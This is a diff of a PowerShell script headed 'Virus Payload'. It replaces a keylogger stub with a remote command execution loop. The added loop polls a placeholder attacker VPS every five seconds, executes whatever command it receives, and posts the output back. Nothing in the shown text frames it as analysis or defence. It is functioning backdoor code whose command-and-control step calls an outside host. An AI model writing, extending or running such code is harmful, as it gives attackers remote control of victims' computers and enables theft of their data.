@@ -1,5 +1,4 @@
-# ===== Virus Payload =====
-# Reports system info + keylogger to VPS
+# ===== Virus Payload - Remote Command Execution =====
 
 $VPS_URL = "http://YOUR_VPS_IP:8080"
 
@@ -19,11 +18,29 @@ try {
     Write-Host "Report failed: $_"
 }
 
-# Keylogger - logs to local file
-$logFile = "C:\Users\$username\AppData\Local\Temp\keys.log"
-$hookProc = [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer(
-    [System.Runtime.InteropServices.Marshal]::GetFunctionPointerForDelegate(
-        [System.Runtime.InteropServices.Marshal]::GetDelegateForFunctionPointer([IntPtr]::Zero)
-    )
-)
-Write-Host "Keylogger started. Logging to $logFile"
+# ===== Command Loop =====
+Write-Host "Entering command loop..."
+
+while ($true) {
+    try {
+        $resp = Invoke-WebRequest -Uri "$VPS_URL/get_command" -UseBasicParsing
+        $cmd = ($resp.Content | ConvertFrom-Json).command
+        
+        if ($cmd) {
+            Write-Host "Executing: $cmd"
+            
+            # Execute the command and capture output
+            $output = & powershell -Command $cmd 2>&1 | Out-String
+            
+            # Send output back to VPS
+            $reportBody = "CMD=$cmd`nOUTPUT=$output`nTIME=$(Get-Date -Format 'yyyy-MM-dd HH:mm:ss')"
+            Invoke-WebRequest -Uri "$VPS_URL/report" -Method POST -Body $reportBody -UseBasicParsing
+            Write-Host "Command output sent to VPS"
+        }
+    } catch {
+        Write-Host "Poll error: $_"
+    }
+    
+    # Wait 5 seconds between polls
+    Start-Sleep -Seconds 5
+}
